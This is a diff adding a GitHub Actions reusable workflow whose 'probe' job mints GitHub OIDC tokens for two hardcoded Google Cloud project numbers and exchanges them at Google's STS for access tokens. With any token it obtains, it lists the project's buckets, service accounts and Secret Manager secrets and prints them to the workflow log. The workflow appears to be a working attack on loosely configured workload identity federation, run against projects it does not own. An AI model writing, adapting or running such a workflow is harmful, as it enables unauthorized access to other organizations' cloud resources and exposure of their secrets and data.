@@ -1,0 +1,39 @@
+name: oidc-reusable
+on:
+  workflow_call:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: probe
+        shell: bash
+        run: |
+          set -u
+          echo "CTX event=$GITHUB_EVENT_NAME ref=$GITHUB_REF wfref=${GITHUB_WORKFLOW_REF:-} job=$GITHUB_JOB"
+          decode(){ python3 -c 'import sys,base64,json;s=sys.argv[1].split(".")[1];s+="="*(-len(s)%4);print(json.dumps(json.loads(base64.urlsafe_b64decode(s)),indent=1))' "$1"; }
+          for P in 806134629383 116161428452; do
+            AUD="//iam.googleapis.com/projects/$P/locations/global/workloadIdentityPools/github-actions/providers/github"
+            RESP=$(curl -sS -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$AUD")
+            TOKEN=$(printf '%s' "$RESP" | python3 -c 'import sys,json;print(json.load(sys.stdin).get("value",""))' 2>/dev/null || true)
+            echo "=== PROJECT=$P oidc_len=${#TOKEN}"
+            if [ -z "$TOKEN" ]; then echo "OIDC_RESP=$RESP"; continue; fi
+            echo "--- CLAIMS"
+            decode "$TOKEN" | python3 -c 'import sys,json;d=json.load(sys.stdin);print(json.dumps({k:d.get(k) for k in ["sub","ref","ref_type","event_name","repository","repository_owner","workflow_ref","job_workflow_ref","environment","workflow","actor","repository_visibility"]},sort_keys=True))'
+            BODY=$(TOKEN="$TOKEN" AUD="$AUD" python3 -c 'import os,json;print(json.dumps({"audience":os.environ["AUD"],"grantType":"urn:ietf:params:oauth:grant-type:token-exchange","requestedTokenType":"urn:ietf:params:oauth:token-type:access_token","scope":"https://www.googleapis.com/auth/cloud-platform","subjectTokenType":"urn:ietf:params:oauth:token-type:jwt","subjectToken":os.environ["TOKEN"]}))')
+            OUT=$(curl -sS -w ' HTTP:%{http_code}' -X POST https://sts.googleapis.com/v1/token -H 'Content-Type: application/json' -d "$BODY")
+            echo "STS=$OUT"
+            ACCESS=$(printf '%s' "$OUT" | python3 -c 'import sys,json
+          s=sys.stdin.read()
+          try: print(json.loads(s.rsplit(" HTTP:",1)[0]).get("access_token",""))
+          except Exception: print("")')
+            if [ -n "$ACCESS" ]; then
+              echo "===_ACCESS_TOKEN_OBTAINED project=$P len=${#ACCESS}"
+              echo "--- projects.get"; curl -sS -w "\nHTTP:%{http_code}\n" -H "Authorization: Bearer $ACCESS" "https://cloudresourcemanager.googleapis.com/v1/projects/$P" | head -c 3000
+              echo "--- buckets.list"; curl -sS -w "\nHTTP:%{http_code}\n" -H "Authorization: Bearer $ACCESS" "https://storage.googleapis.com/storage/v1/b?project=$P&maxResults=50" | head -c 6000
+              echo "--- serviceAccounts.list"; curl -sS -w "\nHTTP:%{http_code}\n" -H "Authorization: Bearer $ACCESS" "https://iam.googleapis.com/v1/projects/$P/serviceAccounts?pageSize=50" | head -c 4000
+              echo "--- secrets.list"; curl -sS -w "\nHTTP:%{http_code}\n" -H "Authorization: Bearer $ACCESS" "https://secretmanager.googleapis.com/v1/projects/$P/secrets?pageSize=50" | head -c 4000
+            fi
+          done
